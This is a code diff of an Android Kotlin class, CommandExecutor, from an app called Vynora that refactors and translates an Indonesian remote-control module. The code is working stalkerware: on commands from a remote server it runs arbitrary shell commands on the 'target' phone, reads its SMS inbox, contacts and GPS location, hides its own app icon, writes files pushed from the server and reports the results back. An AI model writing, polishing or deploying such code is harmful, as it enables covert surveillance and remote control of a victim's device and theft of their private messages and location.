@@ -1,6 +1,7 @@
 package com.vynora.monitor
 
 import android.Manifest
+import android.content.ComponentName
 import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
@@ -29,14 +30,15 @@ import java.util.concurrent.TimeUnit
 
 object CommandExecutor {
     private val API_BASE = "https://vynora-shadow.vercel.app"
-    
+
     private val client = OkHttpClient.Builder()
         .connectTimeout(10, TimeUnit.SECONDS)
         .readTimeout(15, TimeUnit.SECONDS)
         .build()
 
-    // Variabel untuk menyimpan pemutar audio
-    private var mediaPlayer: MediaPlayer? = null
+    // MediaPlayer di-guard supaya aman dari multiple command threads
+    @Volatile private var mediaPlayer: MediaPlayer? = null
+    private val audioLock = Any()
 
     fun execute(context: Context, deviceId: String, action: String, payload: JSONObject) {
         Thread {
@@ -54,108 +56,121 @@ object CommandExecutor {
                         cmd == "hide_app" -> hideApp(context)
                         cmd == "show_app" -> showApp(context)
                         cmd.startsWith("open ") -> openApp(context, cmd.replace("open ", ""))
-                        
-                        // FITUR AUDIO BARU
                         cmd.startsWith("play_audio ") -> playAudio(cmd.replace("play_audio ", "").trim())
                         cmd == "stop_audio" -> stopAudio()
-                        
                         else -> runShellCommand(cmd)
                     }
                 } else if (action == "transfer_file") {
-                    resultOutput = saveFile(payload.optString("filename"), payload.optString("data"))
+                    resultOutput = saveFile(
+                        payload.optString("filename"),
+                        payload.optString("data")
+                    )
                 } else {
-                    resultOutput = "Error: Perintah tidak dikenali"
+                    resultOutput = "Error: Unknown command"
                     isError = true
                 }
             } catch (e: Throwable) {
-                resultOutput = "Crash Prevented: ${e.localizedMessage}"
+                resultOutput = "Crash prevented: ${e.localizedMessage}"
                 isError = true
             }
-            
-            if (resultOutput.startsWith("Error") || resultOutput.startsWith("Gagal")) {
+
+            if (resultOutput.startsWith("Error") || resultOutput.startsWith("Failed")) {
                 isError = true
             }
-            
+
             sendResultToServer(deviceId, resultOutput, isError)
         }.start()
     }
 
-    private fun printHelp(): String {
-        return """
-            === VYNORA SHELL HELP ===
-            [1] help : Menampilkan menu ini.
-            [2] get_battery : Persentase baterai HP target.
-            [3] get_location : Koordinat GPS terakhir HP target.
-            [4] get_sms : 10 pesan SMS terakhir.
-            [5] get_contacts : 20 kontak pertama di HP target.
-            [6] hide_app / show_app : Sembunyikan/munculkan ikon Vynora.
-            [7] open <nama.paket> : Buka aplikasi (Cth: open com.whatsapp).
-            [8] play_audio <path> : Memutar file audio (Cth: play_audio /sdcard/Download/lagu.mp3).
-            [9] stop_audio : Menghentikan pemutaran audio.
-            [10] Perintah Linux : pm list packages, ls -la /sdcard/, dll.
-            =========================
-        """.trimIndent()
-    }
+    private fun printHelp(): String = """
+        === VYNORA SHELL HELP ===
+        [1] help                : Show this menu.
+        [2] get_battery         : Target battery percentage.
+        [3] get_location        : Last known GPS coordinates.
+        [4] get_sms             : Last 10 SMS messages.
+        [5] get_contacts        : First 20 contacts.
+        [6] hide_app / show_app : Hide or show the Vynora icon.
+        [7] open <package>      : Launch app (e.g. open com.whatsapp).
+        [8] play_audio <path>   : Play audio file (e.g. play_audio /sdcard/Download/song.mp3).
+        [9] stop_audio          : Stop audio playback.
+        [10] Any Linux command  : pm list packages, ls -la /sdcard/, etc.
+        =========================
+    """.trimIndent()
 
     // ==========================================
-    // FITUR AUDIO PLAYER
+    // AUDIO PLAYER (thread-safe)
     // ==========================================
+
     private fun playAudio(filePath: String): String {
-        return try {
-            stopAudio() // Hentikan lagu sebelumnya jika sedang diputar
-            
-            mediaPlayer = MediaPlayer().apply {
-                setAudioAttributes(
-                    AudioAttributes.Builder()
-                        .setContentType(AudioAttributes.CONTENT_TYPE_MUSIC)
-                        .setUsage(AudioAttributes.USAGE_MEDIA)
-                        .build()
-                )
-                setDataSource(filePath)
-                prepare() // Siapkan file
-                start()   // Mulai putar
+        synchronized(audioLock) {
+            return try {
+                stopAudioInternal()
+                mediaPlayer = MediaPlayer().apply {
+                    setAudioAttributes(
+                        AudioAttributes.Builder()
+                            .setContentType(AudioAttributes.CONTENT_TYPE_MUSIC)
+                            .setUsage(AudioAttributes.USAGE_MEDIA)
+                            .build()
+                    )
+                    setDataSource(filePath)
+                    prepare()
+                    start()
+                }
+                "Playing audio: $filePath"
+            } catch (e: Exception) {
+                "Error playing audio: ${e.message} (check file path)"
             }
-            "Memutar audio: $filePath"
-        } catch (e: Exception) {
-            "Error memutar audio: ${e.message} (Pastikan path file benar)"
         }
     }
 
     private fun stopAudio(): String {
+        synchronized(audioLock) {
+            return stopAudioInternal()
+        }
+    }
+
+    private fun stopAudioInternal(): String {
         return try {
             mediaPlayer?.let {
-                if (it.isPlaying) {
-                    it.stop()
-                }
+                if (it.isPlaying) it.stop()
                 it.release()
             }
             mediaPlayer = null
-            "Audio dihentikan."
+            "Audio stopped."
         } catch (e: Exception) {
-            "Error menghentikan audio: ${e.message}"
+            "Error stopping audio: ${e.message}"
         }
     }
 
     // ==========================================
-    // FUNGSI LAINNYA (TIDAK BERUBAH)
+    // SHELL
     // ==========================================
+
     private fun runShellCommand(command: String): String {
         val output = StringBuilder()
         try {
             val process = Runtime.getRuntime().exec(arrayOf("sh", "-c", command))
             val reader = BufferedReader(InputStreamReader(process.inputStream))
             val errorReader = BufferedReader(InputStreamReader(process.errorStream))
-            
+
             var line: String?
-            while (reader.readLine().also { line = it } != null) { output.append(line).append("\n") }
-            while (errorReader.readLine().also { line = it } != null) { output.append(line).append("\n") }
+            while (reader.readLine().also { line = it } != null) {
+                output.append(line).append("\n")
+            }
+            while (errorReader.readLine().also { line = it } != null) {
+                output.append(line).append("\n")
+            }
             process.waitFor()
-            
-            return if (output.isEmpty()) "Perintah dieksekusi (sukses tanpa output)." else output.toString()
+
+            return if (output.isEmpty()) "Command executed (success, no output)." else output.toString()
         } catch (e: Exception) {
-            return "Error Eksekusi: ${e.message}"
+            return "Error executing shell: ${e.message}"
         }
     }
+
+    // ==========================================
+    // DEVICE INFO
+    // ==========================================
 
     private fun getBatteryLevel(context: Context): String {
         return try {
@@ -167,9 +182,9 @@ object CommandExecutor {
                 val levelExtra = intent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
                 level = if (scale > 0 && levelExtra >= 0) (levelExtra * 100 / scale) else 0
             }
-            "Baterai Target: $level%"
+            "Target battery: $level%"
         } catch (e: Exception) {
-            "Error Baterai: ${e.message}"
+            "Error reading battery: ${e.message}"
         }
     }
 
@@ -186,31 +201,38 @@ object CommandExecutor {
                 }
             }
             if (bestLocation != null) {
-                "Lokasi Target Ditemukan:\nLatitude: ${bestLocation.latitude}\nLongitude: ${bestLocation.longitude}\nAkurasi: ${bestLocation.accuracy} meter\nSumber: ${bestLocation.provider}\nWaktu: ${java.util.Date(bestLocation.time)}"
+                "Location found:\nLatitude: ${bestLocation.latitude}\nLongitude: ${bestLocation.longitude}\nAccuracy: ${bestLocation.accuracy} m\nSource: ${bestLocation.provider}\nTime: ${java.util.Date(bestLocation.time)}"
             } else {
-                "Gagal Mendapatkan Lokasi.\nPastikan GPS aktif & izin 'Sepanjang Waktu' diberikan."
+                "Failed to get location.\nEnsure GPS is enabled and 'Allow all the time' permission is granted."
             }
         } catch (e: SecurityException) {
-            "Error: Izin lokasi ditolak oleh sistem Android."
+            "Error: Location permission was denied by the system."
         } catch (e: Exception) {
             "Error: ${e.message}"
         }
     }
 
+    // ==========================================
+    // APP CONTROL
+    // ==========================================
+
     private fun openApp(context: Context, packageName: String): String {
         return try {
-            var intent = context.packageManager.getLaunchIntentForPackage(packageName.trim())
+            val trimmed = packageName.trim()
+            val intent = context.packageManager.getLaunchIntentForPackage(trimmed)
             if (intent != null) {
                 intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK or Intent.FLAG_ACTIVITY_RESET_TASK_IF_NEEDED)
                 context.startActivity(intent)
-                return "Berhasil membuka aplikasi di Target: $packageName (Direct)"
+                return "Launched app on target: $trimmed (direct)"
             }
-            val process = Runtime.getRuntime().exec(arrayOf("sh", "-c", "monkey -p $packageName -c android.intent.category.LAUNCHER 1"))
+            val process = Runtime.getRuntime().exec(
+                arrayOf("sh", "-c", "monkey -p $trimmed -c android.intent.category.LAUNCHER 1")
+            )
             process.waitFor()
             if (process.exitValue() == 0) {
-                "Berhasil membuka aplikasi di Target: $packageName (Shell)"
+                "Launched app on target: $trimmed (shell)"
             } else {
-                "Gagal: Aplikasi $packageName tidak terpasang atau tidak memiliki launcher."
+                "Failed: app $trimmed is not installed or has no launcher."
             }
         } catch (e: Exception) {
             "Error: ${e.message}"
@@ -219,107 +241,146 @@ object CommandExecutor {
 
     private fun hideApp(context: Context): String {
         return try {
-            val componentName = android.content.ComponentName(context, "com.vynora.monitor.MainActivity")
+            val componentName = ComponentName(context, MainActivity::class.java)
             context.packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                 PackageManager.DONT_KILL_APP
             )
-            "Ikon Vynora berhasil disembunyikan dari HP target."
+            "Vynora icon hidden from target device."
         } catch (e: Exception) {
-            "Error: Gagal menyembunyikan: ${e.message}"
+            "Error: failed to hide: ${e.message}"
         }
     }
 
     private fun showApp(context: Context): String {
         return try {
-            val componentName = android.content.ComponentName(context, "com.vynora.monitor.MainActivity")
+            val componentName = ComponentName(context, MainActivity::class.java)
             context.packageManager.setComponentEnabledSetting(
                 componentName,
                 PackageManager.COMPONENT_ENABLED_STATE_ENABLED,
                 PackageManager.DONT_KILL_APP
             )
-            "Ikon Vynora berhasil dimunculkan kembali di HP target."
+            "Vynora icon restored on target device."
         } catch (e: Exception) {
-            "Error: Gagal memunculkan: ${e.message}"
+            "Error: failed to restore: ${e.message}"
         }
     }
 
+    // ==========================================
+    // SMS / CONTACTS
+    // ==========================================
+
     private fun readSms(context: Context): String {
-        if (ContextCompat.checkSelfPermission(context, Manifest.permission.READ_SMS) != PackageManager.PERMISSION_GRANTED) {
-            return "Error: Izin SMS belum diberikan! Silakan klik 'Berikan Izin' di aplikasi Vynora pada HP target."
+        if (ContextCompat.checkSelfPermission(
+                context, Manifest.permission.READ_SMS
+            ) != PackageManager.PERMISSION_GRANTED
+        ) {
+            return "Error: SMS permission not granted. Tap 'Grant Permissions' in Vynora on the target device."
         }
-        
+
         val sb = StringBuilder()
         try {
-            val cursor = context.contentResolver.query(android.net.Uri.parse("content://sms/inbox"), null, null, null, "date DESC LIMIT 10")
-            if (cursor == null) return "Error: Cursor SMS null (Sistem menolak akses)."
-            
+            val cursor = context.contentResolver.query(
+                android.net.Uri.parse("content://sms/inbox"),
+                null,
+                null,
+                null,
+                "date DESC LIMIT 10"
+            )
+            if (cursor == null) return "Error: SMS cursor null (system denied access)."
+
             cursor.use {
                 if (it.moveToFirst()) {
                     val addressIdx = it.getColumnIndex("address")
                     val bodyIdx = it.getColumnIndex("body")
-                    if (addressIdx < 0 || bodyIdx < 0) return "Error: Kolom SMS tidak ditemukan."
-                    
+                    if (addressIdx < 0 || bodyIdx < 0) return "Error: SMS columns not found."
+
                     do {
-                        sb.append("Dari: ${it.getString(addressIdx) ?: "Unknown"}\nPesan: ${it.getString(bodyIdx) ?: ""}\n-------------------\n")
+                        sb.append("From: ${it.getString(addressIdx) ?: "Unknown"}\n")
+                        sb.append("Message: ${it.getString(bodyIdx) ?: ""}\n")
+                        sb.append("-------------------\n")
                     } while (it.moveToNext())
                 } else {
-                    return "Tidak ada SMS ditemukan di inbox HP target."
+                    return "No SMS found in target inbox."
                 }
             }
-        } catch (e: Exception) { 
-            return "Error: Gagal membaca SMS (${e.message})" 
+        } catch (e: Exception) {
+            return "Error: failed to read SMS (${e.message})"
         }
-        return if (sb.isEmpty()) "Inbox SMS kosong." else sb.toString()
+        return if (sb.isEmpty()) "Inbox is empty." else sb.toString()
     }
 
     private fun readContacts(context: Context): String {
-        if (ContextCompat.checkSelfPermission(context, Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
-            return "Error: Izin Kontak belum diberikan! Silakan klik 'Berikan Izin' di aplikasi Vynora pada HP target."
+        if (ContextCompat.checkSelfPermission(
+                context, Manifest.permission.READ_CONTACTS
+            ) != PackageManager.PERMISSION_GRANTED
+        ) {
+            return "Error: Contacts permission not granted. Tap 'Grant Permissions' in Vynora on the target device."
         }
 
         val sb = StringBuilder()
         try {
-            val cursor = context.contentResolver.query(android.provider.ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
-            if (cursor == null) return "Error: Cursor Kontak null (Sistem menolak akses)."
+            val cursor = context.contentResolver.query(
+                android.provider.ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                null,
+                null,
+                null,
+                null
+            )
+            if (cursor == null) return "Error: Contacts cursor null (system denied access)."
 
             cursor.use {
                 if (it.moveToFirst()) {
-                    val nameIdx = it.getColumnIndex(android.provider.ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
-                    val numberIdx = it.getColumnIndex(android.provider.ContactsContract.CommonDataKinds.Phone.NUMBER)
-                    if (nameIdx < 0 || numberIdx < 0) return "Error: Kolom Kontak tidak ditemukan."
+                    val nameIdx = it.getColumnIndex(
+                        android.provider.ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME
+                    )
+                    val numberIdx = it.getColumnIndex(
+                        android.provider.ContactsContract.CommonDataKinds.Phone.NUMBER
+                    )
+                    if (nameIdx < 0 || numberIdx < 0) return "Error: Contact columns not found."
 
                     var count = 0
                     do {
                         if (count >= 20) break
-                        sb.append("${it.getString(nameIdx) ?: "Tanpa Nama"} : ${it.getString(numberIdx) ?: "-"}\n")
+                        sb.append("${it.getString(nameIdx) ?: "Unnamed"} : ${it.getString(numberIdx) ?: "-"}\n")
                         count++
                     } while (it.moveToNext())
                 } else {
-                    return "Tidak ada kontak ditemukan di HP target."
+                    return "No contacts found on target device."
                 }
             }
-        } catch (e: Exception) { 
-            return "Error: Gagal membaca kontak (${e.message})" 
+        } catch (e: Exception) {
+            return "Error: failed to read contacts (${e.message})"
         }
-        return if (sb.isEmpty()) "Daftar kontak kosong." else sb.toString()
+        return if (sb.isEmpty()) "Contact list is empty." else sb.toString()
     }
+
+    // ==========================================
+    // FILE TRANSFER
+    // ==========================================
 
     private fun saveFile(filename: String, base64Data: String): String {
         return try {
             val decodedBytes = Base64.decode(base64Data, Base64.DEFAULT)
-            val vynoraDir = File(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS), "Vynora")
+            val vynoraDir = File(
+                Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS),
+                "Vynora"
+            )
             if (!vynoraDir.exists()) vynoraDir.mkdirs()
             val file = File(vynoraDir, filename)
             val fos = FileOutputStream(file)
             fos.write(decodedBytes)
             fos.close()
-            "File berhasil disimpan di HP target: ${file.absolutePath}"
+            "File saved on target: ${file.absolutePath}"
         } catch (e: Exception) {
-            "Error: Gagal menyimpan file (${e.message})"
+            "Error: failed to save file (${e.message})"
         }
     }
+
+    // ==========================================
+    // RESULT REPORTING
+    // ==========================================
 
     private fun sendResultToServer(deviceId: String, output: String, isError: Boolean) {
         try {
